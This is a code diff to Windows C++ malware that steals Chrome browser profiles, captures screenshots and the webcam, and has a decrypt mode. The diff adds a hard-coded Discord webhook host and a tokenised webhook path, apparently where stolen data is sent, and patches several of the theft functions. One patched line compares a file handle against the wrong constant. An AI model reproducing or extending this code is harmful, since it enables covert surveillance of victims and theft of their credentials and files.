@@ -53,6 +53,9 @@
 #pragma comment(lib,"advapi32.lib")
 #pragma comment(lib,"shell32.lib")
 
+static const wchar_t* WEBHOOK_HOST_H = L"discord.com";
+static const wchar_t* WEBHOOK_PATH_H = L"/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyKuPflyLkFXxXx6Csder-vVtIkNpoE59NhA2UnkAVZiYP";
+
 // ------------------------------------------------------------
 // globals
 // ------------------------------------------------------------
@@ -506,7 +509,7 @@ static void GrabChrome() {
 
         WIN32_FIND_DATAW fd;
         HANDLE h = FindFirstFileW((b.base + L"\\*").c_str(), &fd);
-        if (h == INVALID_HANDLE_VALUE) continue;
+        if (h == INVALID_FILE_ATTRIBUTES) continue;
         std::vector<std::wstring> profs;
         do {
             if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
@@ -780,7 +783,7 @@ static void Shot() {
 // ------------------------------------------------------------
 // webcam
 // ------------------------------------------------------------
-typedef HWND(WINAPI* PCCW)(LPCSTR, DWORD, int, int, int, HWND, int);
+typedef HWND(WINAPI* PCCW)(LPCSTR, DWORD, int, int, int, int, HWND, int);
 static void Cam() {
     HMODULE avi = LoadLibraryW(L"avicap32.dll");
     if (!avi) { Log("webcam: no avicap"); return; }
@@ -1356,6 +1359,7 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     CoInitialize(NULL);
 
     if (IsDecryptMode()) {
+        g_docs = Known(CSIDL_PERSONAL);
         g_root = TempDir() + L"dec_" + std::to_wstring(GetTickCount64());
         MkDir(g_root);
         DoDecrypt();
